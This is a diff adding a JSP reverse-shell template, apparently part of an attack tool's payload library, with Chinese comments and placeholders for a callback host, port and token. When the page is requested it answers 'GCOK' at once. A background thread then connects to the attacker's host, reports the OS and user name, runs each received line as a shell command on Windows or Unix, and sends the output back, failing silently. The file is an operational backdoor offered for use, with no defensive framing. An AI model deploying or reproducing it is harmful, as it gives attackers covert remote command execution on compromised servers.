@@ -1,0 +1,52 @@
+<%@ page import="java.io.*,java.net.*" %><%
+// 反弹执行件（GC1 协议——gouchen 语言包；占位符渲染后使用）
+// HTTP 触发面：先回固定长度确认体（GCOK）再后台回连——触发请求不等回连。
+response.setHeader("Content-Length", "4");
+byte[] gcAck = "GCOK".getBytes("UTF-8");
+response.getOutputStream().write(gcAck);
+response.flushBuffer();
+final String gcHost = "{callback_host}";
+final int gcPort = Integer.parseInt("{callback_port}");
+final String gcToken = "{token}";
+final String gcIdent = System.getProperty("os.name") + " "
+    + System.getProperty("os.version") + "@" + System.getProperty("user.name");
+new Thread(() -> {
+    try {
+        Socket gcSock = new Socket(gcHost, gcPort);
+        BufferedWriter gcW = new BufferedWriter(
+            new OutputStreamWriter(gcSock.getOutputStream(), "UTF-8"));
+        gcW.write("GC1 " + gcToken + " " + gcIdent + "\n");
+        gcW.flush();
+        BufferedReader gcR = new BufferedReader(
+            new InputStreamReader(gcSock.getInputStream(), "UTF-8"));
+        String gcCmd;
+        while ((gcCmd = gcR.readLine()) != null) {
+            gcCmd = gcCmd.trim();
+            if (gcCmd.isEmpty()) { continue; }
+            boolean gcWin = System.getProperty("os.name").toLowerCase().contains("win");
+            String[] gcSh = gcWin
+                ? new String[] { "cmd", "/c", gcCmd + " 2>&1" }
+                : new String[] { "/bin/sh", "-c", gcCmd + " 2>&1" };
+            Process gcP = new ProcessBuilder(gcSh).start();
+            ByteArrayOutputStream gcB = new ByteArrayOutputStream();
+            InputStream gcIs = gcP.getInputStream();
+            byte[] gcBuf = new byte[8192];
+            int gcN;
+            while ((gcN = gcIs.read(gcBuf)) != -1) {
+                if (gcB.size() < 65536) {
+                    gcB.write(gcBuf, 0, Math.min(gcN, 65536 - gcB.size()));
+                }
+            }
+            int gcRc = gcP.waitFor();
+            byte[] gcOut = gcB.toByteArray();
+            gcW.write("GC2 " + gcRc + " " + gcOut.length + "\n");
+            gcW.flush();
+            gcSock.getOutputStream().write(gcOut);
+            gcSock.getOutputStream().flush();
+        }
+        gcSock.close();
+    } catch (Exception gcE) {
+        // 回连失败静默退出（触发面已回 GCOK——诊断走监听侧）
+    }
+}).start();
+%>
